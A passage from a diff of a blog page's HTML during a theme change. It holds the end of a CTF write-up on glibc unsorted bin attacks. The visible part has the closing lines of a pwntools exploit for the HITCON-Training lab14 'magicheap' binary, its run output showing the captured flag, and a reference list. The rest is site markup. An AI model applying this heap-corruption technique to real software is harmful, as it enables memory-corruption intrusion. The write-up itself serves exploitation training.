class="hljs-comment"># 0</span><br>create_heap(<span class="hljs-number">0x80</span>, <span class="hljs-string">b&quot;dada&quot;</span>)  <span class="hljs-comment"># 1</span><br><span class="hljs-comment"># in order not to merge into top chunk</span><br>create_heap(<span class="hljs-number">0x20</span>, <span class="hljs-string">b&quot;dada&quot;</span>)  <span class="hljs-comment"># 2</span><br><br>del_heap(<span class="hljs-number">1</span>)<br><br>magic = <span class="hljs-number">0x6020c0</span><br>fd = <span class="hljs-number">0</span><br>bk = magic - <span class="hljs-number">0x10</span><br><br>edit_heap(<span class="hljs-number">0</span>, <span class="hljs-number">0x20</span> + <span class="hljs-number">0x20</span>, <span class="hljs-string">b&quot;a&quot;</span> * <span class="hljs-number">0x20</span> + p64(<span class="hljs-number">0</span>) + p64(<span class="hljs-number">0x91</span>) + p64(fd) + p64(bk))<br>create_heap(<span class="hljs-number">0x80</span>, <span class="hljs-string">b&quot;dada&quot;</span>)  <span class="hljs-comment"># trigger unsorted bin attack</span><br>r.recvuntil(<span class="hljs-string">b&quot;:&quot;</span>)<br>r.sendline(<span class="hljs-string">b&quot;4869&quot;</span>)<br>r.interactive()<br></code></pre></td></tr></table></figure>
 
 <p>pwned!</p>
-<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta prompt_"># </span><span class="language-bash">ctf @ 646be31c85ae <span class="keyword">in</span> ~/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14 [5:44:05]</span></span><br><span class="line"><span class="meta prompt_">$ </span><span class="language-bash">python3 exp.py</span></span><br><span class="line">[+] Starting local process &#x27;./magicheap&#x27;: pid 887</span><br><span class="line">[*] Switching to interactive mode</span><br><span class="line">SuccessFul</span><br><span class="line">--------------------------------</span><br><span class="line">       Magic Heap Creator</span><br><span class="line">--------------------------------</span><br><span class="line"> 1. Create a Heap</span><br><span class="line"> 2. Edit a Heap</span><br><span class="line"> 3. Delete a Heap</span><br><span class="line"> 4. Exit</span><br><span class="line">--------------------------------</span><br><span class="line">Your choice :Congrt !</span><br><span class="line">flag&#123;hack_for_fun!&#125;</span><br><span class="line">--------------------------------</span><br><span class="line">       Magic Heap Creator</span><br><span class="line">--------------------------------</span><br><span class="line"> 1. Create a Heap</span><br><span class="line"> 2. Edit a Heap</span><br><span class="line"> 3. Delete a Heap</span><br><span class="line"> 4. Exit</span><br><span class="line">--------------------------------</span><br><span class="line">Your choice :$</span><br></pre></td></tr></table></figure>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><code class="hljs shell"><span class="hljs-meta prompt_"># </span><span class="language-bash">ctf @ 646be31c85ae <span class="hljs-keyword">in</span> ~/CTF-Workspace/unsortedbin-attack/hitcontraining-lab14 [5:44:05]</span><br><span class="hljs-meta prompt_">$ </span><span class="language-bash">python3 exp.py</span><br>[+] Starting local process &#x27;./magicheap&#x27;: pid 887<br>[*] Switching to interactive mode<br>SuccessFul<br>--------------------------------<br>       Magic Heap Creator<br>--------------------------------<br> 1. Create a Heap<br> 2. Edit a Heap<br> 3. Delete a Heap<br> 4. Exit<br>--------------------------------<br>Your choice :Congrt !<br>flag&#123;hack_for_fun!&#125;<br>--------------------------------<br>       Magic Heap Creator<br>--------------------------------<br> 1. Create a Heap<br> 2. Edit a Heap<br> 3. Delete a Heap<br> 4. Exit<br>--------------------------------<br>Your choice :$<br></code></pre></td></tr></table></figure>
 
 
 <h2 id="References"><a href="#References" class="headerlink" title="References"></a>References</h2><ul>
 <li><p>CTF Wiki</p>
 <ul>
-<li><span class="exturl" data-url="aHR0cHM6Ly9jdGYtd2lraS5vcmcvcHduL2xpbnV4L3VzZXItbW9kZS9oZWFwL3B0bWFsbG9jMi91bnNvcnRlZC1iaW4tYXR0YWNrLyMyMDE2LTBjdGYtemVyb3N0b3JhZ2Ut">Unsorted Bin Attack</span></li>
+<li><a target="_blank" rel="noopener" href="https://ctf-wiki.org/pwn/linux/user-mode/heap/ptmalloc2/unsorted-bin-attack/#2016-0ctf-zerostorage-">Unsorted Bin Attack</a></li>
 </ul>
 </li>
 <li><p>CSDN</p>
 <ul>
-<li><span class="exturl" data-url="aHR0cHM6Ly9ibG9nLmNzZG4ubmV0L3FxXzQxMjAyMjM3L2FydGljbGUvZGV0YWlscy8xMTI1ODk4OTk=">hollk - 好好说话之Unsorted Bin</span></li>
+<li><a target="_blank" rel="noopener" href="https://blog.csdn.net/qq_41202237/article/details/112589899">hollk - 好好说话之Unsorted Bin</a></li>
 </ul>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly9ibG9nLndqaHdqaG4uY29tL3Bvc3RzL2hpdGNvbi10cmFpbmluZy1sYWIxNC11bnNvcnRlZC1iaW4tYXR0YWNrLW1hZ2ljaGVhcC16amN0Zi0yMDE5ZWFzeWhlYXAv">WJH’s Blog- HITCON Training Lab14 Unsorted Bin Attack Magicheap &amp; [ZJCTF 2019]EasyHeap</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://blog.wjhwjhn.com/posts/hitcon-training-lab14-unsorted-bin-attack-magicheap-zjctf-2019easyheap/">WJH’s Blog- HITCON Training Lab14 Unsorted Bin Attack Magicheap &amp; [ZJCTF 2019]EasyHeap</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cDovL2xpdWwxNG4udG9wLzIwMjAvMDIvMjEvVW5zb3J0ZWQtYmluLWF0dGFjay1sYWIxNC1tYWdpYy1oZWFwLw==">LiuLian - [Unsorted bin attack] lab14 magic heap</span></p>
+<li><p><a target="_blank" rel="noopener" href="http://liul14n.top/2020/02/21/Unsorted-bin-attack-lab14-magic-heap/">LiuLian - [Unsorted bin attack] lab14 magic heap</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL2Jhc2gtYy9ISVRDT04tVHJhaW5pbmctV3JpdGV1cC9ibG9iL21hc3Rlci93cml0ZXVwLm1k">M4x@10.0.0.55 - HITCON-Training-Writeup</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://github.com/bash-c/HITCON-Training-Writeup/blob/master/writeup.md">M4x@10.0.0.55 - HITCON-Training-Writeup</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly96aHVhbmxhbi56aGlodS5jb20vcC8zOTAzOTgyMjI=">知乎 - 看雪 - Pwn堆利用学习——Unsortedbin Attack——HITCON_Training_lab14_magicheap</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://zhuanlan.zhihu.com/p/390398222">知乎 - 看雪 - Pwn堆利用学习——Unsortedbin Attack——HITCON_Training_lab14_magicheap</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly9saW5rcHduLmdpdGh1Yi5pby8yMDI1LzA3LzE4L3Vuc29ydGVkLWJpbi1hdHRhY2sv">网络幻影 - unsorted bin attack</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://linkpwn.github.io/2025/07/18/unsorted-bin-attack/">网络幻影 - unsorted bin attack</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly9oYWNrdHJpY2tzLndpa2kvemgvYmluYXJ5LWV4cGxvaXRhdGlvbi9saWJjLWhlYXAvdW5zb3J0ZWQtYmluLWF0dGFjay5odG1s">HackTricks - Unsorted Bin Attack</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://hacktricks.wiki/zh/binary-exploitation/libc-heap/unsorted-bin-attack.html">HackTricks - Unsorted Bin Attack</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly94ei5hbGl5dW4uY29tL25ld3MvNjg0Nw==">先知 - ama2in9 - 深入理解unsorted bin attack</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://xz.aliyun.com/news/6847">先知 - ama2in9 - 深入理解unsorted bin attack</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly93aWtpLm1yc2t5ZS5jbi9Qd24vZ2xpYmMtaGVhcC91bnNvcnRlZF9iaW5fYXR0YWNrLyNoaXRjb24tdHJhaW5pbmctbGFiMTQtbWFnaWMtaGVhcA==">SkYe Wiki - Unsorted Bin Attack</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://wiki.mrskye.cn/Pwn/glibc-heap/unsorted_bin_attack/#hitcon-training-lab14-magic-heap">SkYe Wiki - Unsorted Bin Attack</a></p>
 </li>
-<li><p><span class="exturl" data-url="aHR0cHM6Ly93d3cuY25ibG9ncy5jb20veGlhb2NoYW5nZS9wLzE4MjA2NzYy">cnblogs - 山西小嫦娥 - PWN系列-Unsorted Bin Attack</span></p>
+<li><p><a target="_blank" rel="noopener" href="https://www.cnblogs.com/xiaochange/p/18206762">cnblogs - 山西小嫦娥 - PWN系列-Unsorted Bin Attack</a></p>
 </li>
 </ul>
 
-      <div class="tags">
-          <a href="/tags/Heap/" rel="tag"><i class="ic i-tag"></i> Heap</a>
-          <a href="/tags/Pwn/" rel="tag"><i class="ic i-tag"></i> Pwn</a>
-          <a href="/tags/Unsorted-Bin-Attack/" rel="tag"><i class="ic i-tag"></i> Unsorted Bin Attack</a>
-      </div>
-  </div>
-
-   <footer>
-
-    <div class="meta">
-  <span class="item">
-    <span class="icon">
-      <i class="ic i-calendar-check"></i>
-    </span>
-    <span class="text">更新于</span>
-    <time title="修改时间：2026-05-30 00:25:27" itemprop="dateModified" datetime="2026-05-30T00:25:27+08:00">2026-05-30</time>
-  </span>
-</div>
-
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+    <div class="post-meta mr-3 d-flex align-items-center">
+      <i class="iconfont icon-category"></i>
       
 
-<div id="copyright">
-<ul>
-  <li class="author">
-    <strong>本文作者： </strong>Rainie <i class="ic i-at"><em>@</em></i>Rainie的碎碎念
-  </li>
-  <li class="link">
-    <strong>本文链接：</strong>
-    <a href="https://zer0ptr.github.io/2026/04/06/unsortedbin-attack/" title="Linux Heap PWN：Unsorted Bin Attack">https://zer0ptr.github.io/2026/04/06/unsortedbin-attack/</a>
-  </li>
-  <li class="license">
-    <strong>版权声明： </strong>本站所有文章除特别声明外，均采用 <span class="exturl" data-url="aHR0cHM6Ly9jcmVhdGl2ZWNvbW1vbnMub3JnL2xpY2Vuc2VzL2J5LW5jLXNhLzQuMC9kZWVkLnpo"><i class="ic i-creative-commons"><em>(CC)</em></i>BY-NC-SA</span> 许可协议。转载请注明出处！
-  </li>
-</ul>
+<span class="category-chains">
+  
+  
+    
+      <span class="category-chain">
+        
+  <a href="/categories/Heap/" class="category-chain-item">Heap</a>
+  
+  
+
+      </span>
+    
+  
+</span>
+
+    </div>
+  
+  
+    <div class="post-meta">
+      <i class="iconfont icon-tags"></i>
+      
+        <a href="/tags/Heap/" class="print-no-link">#Heap</a>
+      
+        <a href="/tags/Pwn/" class="print-no-link">#Pwn</a>
+      
+        <a href="/tags/Unsorted-Bin-Attack/" class="print-no-link">#Unsorted Bin Attack</a>
+      
+    </div>
+  
 </div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>Linux Heap PWN：Unsorted Bin Attack</div>
+      <div>https://zer0ptr.github.io/2026/04/06/unsortedbin-attack/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>Rainie</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2026年4月6日</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>更新于</div>
+          <div>2026年5月30日</div>
+        </div>
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-cc-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2026/04/06/largebin-attack/" title="Linux Heap PWN：Large Bin Attack">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">Linux Heap PWN：Large Bin Attack</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2026/03/29/fastbin-attack/" title="Fast Bin Attack">
+                        <span class="hidden-mobile">Fast Bin Attack</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+    <div id="giscus" class="giscus"></div>
+    <script type="text/javascript">
+      Fluid.utils.loadComments('#giscus', function() {
+        var options = {"repo":"zer0ptr/zer0ptr.github.io","repo-id":"R_kgDOQ7_WQA","category":"Q&A","category-id":"DIC_kwDOQ7_WQM4C1Wz3","theme-light":"light","theme-dark":"dark","mapping":"pathname","reactions-enabled":1,"emit-metadata":0,"input-position":"top","lang":"zh-CN"};
+        var attributes = {};
+        for (let option in options) {
+          if (!option.startsWith('theme-')) {
+            var key = option.startsWith('data-') ? option : 'data-' + option;
+            attributes[key] = options[option];
+          }
+        }
+        var light = 'light';
+        var dark = 'dark';
+        window.GiscusThemeLight = light;
+        window.GiscusThemeDark = dark;
+        attributes['data-theme'] = document.documentElement.getAttribute('data-user-color-scheme') === 'dark' ? dark : light;
+        for (let attribute in attributes) {
+          var value = attributes[attribute];
+          if (value === undefined || value === null || value === '') {
+            delete attributes[attribute];
+          }
+        }
+        var s = document.createElement('script');
+        s.setAttribute('src', 'https://giscus.app/client.js');
+        s.setAttribute('crossorigin', 'anonymous');
+        for (let attribute in attributes) {
+          s.setAttribute(attribute, attributes[attribute]);
+        }
+        var ss = document.getElementsByTagName('script');
+        var e = ss.length > 0 ? ss[ss.length - 1] : document.head || document.documentElement;
+        e.parentNode.insertBefore(s, e.nextSibling);
+      });
+    </script>
+    <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+  
+  
+
+
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+    
+
+    
+  </main>
+
+  <footer>
+    <div class="footer-inner">
+  
+    <div class="footer-content">
+       <br> <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> <br> <a href="https://icp.gov.moe/?keyword=20260320" target="_blank" rel="noopener nofollow">萌ICP备20260320号</a> <br> 
+    </div>
+  
+  
+    <div class="statistics">
+  
+  
+
+  
+    
+      <span id="busuanzi_container_site_pv" style="display: none">
+        总访问量 
+        <span id="busuanzi_value_site_pv"></span>
+         次
+      </span>
+    
+    
+      <span id="busuanzi_container_site_uv" style="display: none">
+        总访客数 
+        <span id="busuanzi_value_site_uv"></span>
+         人
+      </span>
+    
+    
+
+  
+
+</div>
+
+  
+  
+</div>
+
 
   </footer>
 
-</article>
-
-  </div>
+  <!-- Scripts -->
   
+  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
+  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
 
-<div class="post-nav">
-    <div class="item left">
-      
-
-  <a href="/2026/03/29/fastbin-attack/" itemprop="url" rel="prev" data-background-image="&#x2F;images&#x2F;bg&#x2F;1.jpg" title="Fast Bin Attack">
-  <span class="type">上一篇</span>
-  <span class="category"><i class="ic i-flag"></i> Heap</span>
-  <h3>Fast Bin Attack</h3>
-  </a>
-
-    </div>
-    <div class="item right">
-      
-
-  <a href="/2026/04/06/largebin-attack/" itemprop="url" rel="next" data-background-image="&#x2F;images&#x2F;bg&#x2F;7.jpg" title="Linux Heap PWN：Large Bin Attack">
-  <span class="type">下一篇</span>
-  <span class="category"><i class="ic i-flag"></i> Heap</span>
-  <h3>Linux Heap PWN：Large Bin Attack</h3>
-  </a>
-
-    </div>
-</div>
-
-  
-  <div class="wrap" id="comments"></div>
+  <script>
+    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
+    NProgress.start()
+    window.addEventListener('load', function() {
+      NProgress.done();
+    })
+  </script>
 
 
-        </div>
-        <div id="sidebar">
-          
-
-<div class="inner">
-
-  <div class="panels">
-    <div class="inner">
-      <div class="contents panel pjax" data-title="文章目录">
-          <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Description"><span class="toc-number">1.</span> <span class="toc-text">Description</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%9B%9E%E9%A1%BE"><span class="toc-number">1.1.</span> <span class="toc-text">回顾</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#Unsorted-Bin%E7%9A%84%E5%9F%BA%E6%9C%AC%E6%9D%A5%E6%BA%90"><span class="toc-number">1.1.1.</span> <span class="toc-text">Unsorted Bin的基本来源</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E5%9F%BA%E6%9C%AC%E4%BD%BF%E7%94%A8%E6%83%85%E5%86%B5"><span class="toc-number">1.1.2.</span> <span class="toc-text">基本使用情况</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%B7%B1%E5%85%A5%E7%9C%8B%E7%9C%8Bunsorted-bin%E5%AE%9E%E7%8E%B0"><span class="toc-number">1.1.3.</span> <span class="toc-text">深入看看unsorted bin实现</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Unsorted-Bin-Leak"><span class="toc-number">2.</span> <span class="toc-text">Unsorted Bin Leak</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Unsorted-Bin%E7%9A%84%E7%BB%93%E6%9E%84"><span class="toc-number">2.1.</span> <span class="toc-text">Unsorted Bin的结构</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Leak%E5%8E%9F%E7%90%86"><span class="toc-number">2.2.</span> <span class="toc-text">Leak原理</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%80%9A%E8%BF%87-malloc-trim-%E5%87%BD%E6%95%B0%E5%BE%97%E5%87%BA"><span class="toc-number">2.2.1.</span> <span class="toc-text">通过 malloc_trim 函数得出</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E9%80%9A%E8%BF%87-malloc-hook-%E7%9B%B4%E6%8E%A5%E7%AE%97%E5%87%BA"><span class="toc-number">2.2.2.</span> <span class="toc-text">通过 __malloc_hook 直接算出</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E7%8E%B0-Leak-%E7%9A%84%E6%96%B9%E6%B3%95"><span class="toc-number">2.3.</span> <span class="toc-text">实现 Leak 的方法</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Unsorted-Bin-Attack-%E5%8E%9F%E7%90%86"><span class="toc-number">3.</span> <span class="toc-text">Unsorted Bin Attack 原理</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E4%B8%8D%E6%B7%B1%E5%85%A5%E4%B9%9F%E4%B8%8D%E7%9F%A5%E9%81%93%E6%B5%85%E4%B8%8D%E6%B5%85%E5%87%BA"><span class="toc-number">3.1.</span> <span class="toc-text">不深入也不知道浅不浅出</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#HITCON-Training-Lab14"><span class="toc-number">4.</span> <span class="toc-text">HITCON-Training Lab14</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Checksec"><span class="toc-number">4.1.</span> <span class="toc-text">Checksec</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E9%9D%99%E6%80%81%E5%88%86%E6%9E%90"><span class="toc-number">4.2.</span> <span class="toc-text">静态分析</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#Exploit"><span class="toc-number">4.3.</span> <span class="toc-text">Exploit</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#References"><span class="toc-number">5.</span> <span class="toc-text">References</span></a></li></ol>
-      </div>
-      <div class="related panel pjax" data-title="系列文章">
-        <ul>
-          <li><a href="/2026/02/06/heap_glibc_malloc_chunk/" rel="bookmark" title="glibc_malloc_chunk,bin,threading,arena,system_call">glibc_malloc_chunk,bin,threading,arena,system_call</a></li><li><a href="/2026/02/07/offbyone/" rel="bookmark" title="Linux Heap PWN：offbyone">Linux Heap PWN：offbyone</a></li><li><a href="/2026/02/09/chunk-extend-overlapping/" rel="bookmark" title="Chunk Extend and Overlapping">Chunk Extend and Overlapping</a></li><li><a href="/2026/02/11/heap-ptmalloc2-unlink/" rel="bookmark" title="Unlink Attack">Unlink Attack</a></li><li><a href="/2026/02/20/use-after-free-learning/" rel="bookmark" title="Use After Free">Use After Free</a></li><li><a href="/2026/03/29/fastbin-attack/" rel="bookmark" title="Fast Bin Attack">Fast Bin Attack</a></li><li class="active"><a href="/2026/04/06/unsortedbin-attack/" rel="bookmark" title="Linux Heap PWN：Unsorted Bin Attack">Linux Heap PWN：Unsorted Bin Attack</a></li><li><a href="/2026/04/06/largebin-attack/" rel="bookmark" title="Linux Heap PWN：Large Bin Attack">Linux Heap PWN：Large Bin Attack</a></li>
-        </ul>
-      </div>
-      <div class="overview panel" data-title="站点概览">
-        <div class="author" itemprop="author" itemscope itemtype="http://schema.org/Person">
-  <img class="image" itemprop="image" alt="Rainie"
-      data-src="/images/avatar.jpg">
-  <p class="name" itemprop="name">Rainie</p>
-  <div class="description" itemprop="description"></div>
-</div>
-
-<nav class="state">
-    <div class="item posts">
-      <a href="/archives/">
-        <span class="count">30</span>
-        <span class="name">文章</span>
-      </a>
-    </div>
-    <div class="item categories">
-      <a href="/categories/">
-        <span class="count">9</span>
-        <span class="name">分类</span>
-      </a>
-    </div>
-    <div class="item tags">
-      <a href="/tags/">
-        <span class="count">51</span>
-        <span class="name">标签</span>
-      </a>
-    </div>
-</nav>
-
-<div class="social">
-      <span class="exturl item github" data-url="aHR0cHM6Ly9naXRodWIuY29tL3plcjBwdHI=" title="https:&#x2F;&#x2F;github.com&#x2F;zer0ptr"><i class="ic i-github"></i></span>
-      <span class="exturl item twitter" data-url="aHR0cHM6Ly90d2l0dGVyLmNvbS96ZXIwcHRy" title="https:&#x2F;&#x2F;twitter.com&#x2F;zer0ptr"><i class="ic i-twitter"></i></span>
-      <span class="exturl item zhihu" data-url="aHR0cHM6Ly93d3cuemhpaHUuY29tL3Blb3BsZS9yYWluaWV6aGVuZw==" title="https:&#x2F;&#x2F;www.zhihu.com&#x2F;people&#x2F;rainiezheng"><i class="ic i-zhihu"></i></span>
-      <span class="exturl item music" data-url="aHR0cHM6Ly9tdXNpYy4xNjMuY29tLyMvdXNlci9ob21lP2lkPTk2OTQyNDg2ODk=" title="https:&#x2F;&#x2F;music.163.com&#x2F;#&#x2F;user&#x2F;home?id&#x3D;9694248689"><i class="ic i-cloud-music"></i></span>
-      <span class="exturl item about" data-url="aHR0cHM6Ly9jdi56ZXIwcHRyLmljdS8=" title="https:&#x2F;&#x2F;cv.zer0ptr.icu&#x2F;"><i class="ic i-address-card"></i></span>
-      <span class="exturl item email" data-url="bWFpbHRvOmlzemhlbmdoYWlsaW5AZ21haWwuY29t" title="mailto:iszhenghailin@gmail.com"><i class="ic i-envelope"></i></span>
-</div>
-
-<ul class="menu">
-  
-    
-  <li class="item">
-    <a href="/" rel="section"><i class="ic i-home"></i>首页</a>
-  </li>
-
-    
-  <li class="item">
-    <a href="/about/" rel="section"><i class="ic i-user"></i>关于</a>
-  </li>
-
-        
-  <li class="item">
-    <a href="/archives/" rel="section"><i class="ic i-list-alt"></i>归档</a>
-  </li>
-
-        
-  <li class="item">
-    <a href="/categories/" rel="section"><i class="ic i-th"></i>分类</a>
-  </li>
-
-        
-  <li class="item">
-    <a href="/tags/" rel="section"><i class="ic i-tags"></i>标签</a>
-  </li>
-
-  </ul>
-    
-  <li class="item">
-    <a href="/links/" rel="section"><i class="ic i-heart"></i>friends</a>
-  </li>
+<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
+<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
+<script  src="/js/events.js" ></script>
+<script  src="/js/plugins.js" ></script>
 
 
-</ul>
-
-      </div>
-    </div>
-  </div>
-
-  <ul id="quick">
-    <li class="prev pjax">
-        <a href="/2026/03/29/fastbin-attack/" rel="prev" title="上一篇"><i class="ic i-chevron-left"></i></a>
-    </li>
-    <li class="up"><i class="ic i-arrow-up"></i></li>
-    <li class="down"><i class="ic i-arrow-down"></i></li>
-    <li class="next pjax">
-        <a href="/2026/04/06/largebin-attack/" rel="next" title="下一篇"><i class="ic i-chevron-right"></i></a>
-    </li>
-    <li class="percent"></li>
-  </ul>
-</div>
-
-
-        </div>
-        <div class="dimmer"></div>
-      </div>
-    </main>
-    <footer id="footer">
-      <div class="inner">
-        <div class="widgets">
-          
-<div class="rpost pjax">
-  <h2>随机文章</h2>
-  <ul>
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/Paper/" title="分类于 Paper">Paper</a>
-</div>
-
-    <span><a href="/2026/11/04/mphunter/" title="[论文笔记]A Needle is an Outlier in a Haystack: Hunting Malicious PyPI Packages with Code Clustering">[论文笔记]A Needle is an Outlier in a Haystack: Hunting Malicious PyPI Packages with Code Clustering</a></span>
-  </li>
-
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/Heap/" title="分类于 Heap">Heap</a>
-</div>
-
-    <span><a href="/2026/02/07/offbyone/" title="Linux Heap PWN：offbyone">Linux Heap PWN：offbyone</a></span>
-  </li>
-
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/Heap/" title="分类于 Heap">Heap</a>
-</div>
-
-    <span><a href="/2026/04/06/largebin-attack/" title="Linux Heap PWN：Large Bin Attack">Linux Heap PWN：Large Bin Attack</a></span>
-  </li>
-
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/fmtstr/" title="分类于 fmtstr">fmtstr</a>
-</div>
-
-    <span><a href="/2026/01/24/fmtstr-exploit-hijack-retaddr/" title="Hijack retaddr">Hijack retaddr</a></span>
-  </li>
-
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/fmtstr/" title="分类于 fmtstr">fmtstr</a>
-</div>
-
-    <span><a href="/2026/01/24/fmtstr-exploit-hijackgot/" title="Hijack Got">Hijack Got</a></span>
-  </li>
-
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/Unitree/" title="分类于 Unitree">Unitree</a>
-</div>
-
-    <span><a href="/2026/05/06/unitree-debug-learning-1/" title="如何在不拆开机器狗的情况下优雅地对其进行二开">如何在不拆开机器狗的情况下优雅地对其进行二开</a></span>
-  </li>
-
-      
-  <li class="item">
-    
-<div class="breadcrumb">
-<a href="/categories/IOT/" title="分类于 IOT">IOT</a>
-</div>
-
-    <span><a href="/2026/06/07/iot-dlink-cve-2018-7034/" title="D-Link登录信息泄露漏洞复现">D-Link登录信息泄露漏洞复现</a></span>
-  </li>
-
